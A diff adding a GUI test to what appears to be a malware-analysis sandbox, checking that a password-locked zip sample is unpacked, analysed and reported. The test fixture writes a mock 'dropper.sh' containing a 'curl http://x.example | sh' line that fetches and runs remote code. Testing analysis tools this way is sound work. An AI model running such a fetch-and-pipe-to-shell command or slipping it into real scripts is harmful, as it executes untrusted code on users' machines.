@@ -502,3 +502,37 @@ def test_message_boxes_show_text_as_plain_text(qapp, monkeypatch):
     gui = pathlib.Path(widgets.__file__).parent
     offenders = [str(f) for f in gui.rglob("*.py") if f.name != "widgets.py" and static.search(f.read_text("utf-8"))]
     assert offenders == []
+
+
+def test_archive_sample_is_opened_unpacked_and_shown_in_the_report(gui, tmp_path):
+    import pyzipper
+
+    app, ctx, win = gui
+    archive = tmp_path / "locked.zip"
+    with pyzipper.AESZipFile(archive, "w", compression=pyzipper.ZIP_DEFLATED, encryption=pyzipper.WZ_AES) as z:
+        z.setpassword(b"hunter2")
+        z.writestr("dropper.sh", b"curl http://x.example | sh\n" * 20)
+        z.writestr("readme.txt", b"notes")
+    page = win.pages["analyze"]
+    assert pump(app, lambda: page.snap_combo.currentText() == "clean-baseline")
+    page.set_sample(str(archive))
+    # none of the usual passwords fit: Start waits for one
+    assert pump(app, lambda: page.archive_form.isRowVisible(page.password_row), 30)
+    assert not page.start_btn.isEnabled() and page.start_btn.text() == "Open the archive first"
+    page.password.setText("hunter2")
+    page._retry_password()
+    assert pump(app, lambda: page.archive is not None, 30)
+    assert page.member_combo.currentData() == "dropper.sh"  # the largest file is picked first
+    assert page.start_btn.isEnabled()
+    page.start()
+    assert pump(app, lambda: not ctx.analysis_running, 60)
+    assert pump(app, lambda: page.last_analysis_id is not None)
+    win.open_report(page.last_analysis_id)
+    report = win.pages["report"]
+    assert pump(app, lambda: report.report is not None)
+    assert report.title.text().endswith("dropper.sh")
+    assert report.meta["Unpacked from"].text().startswith("dropper.sh from locked.zip (zip, SHA-256 ")
+    assert not report.meta["Unpacked from"].isHidden()
+    from yemu import paths
+
+    assert not any((paths.data_dir() / "unpacked").iterdir())
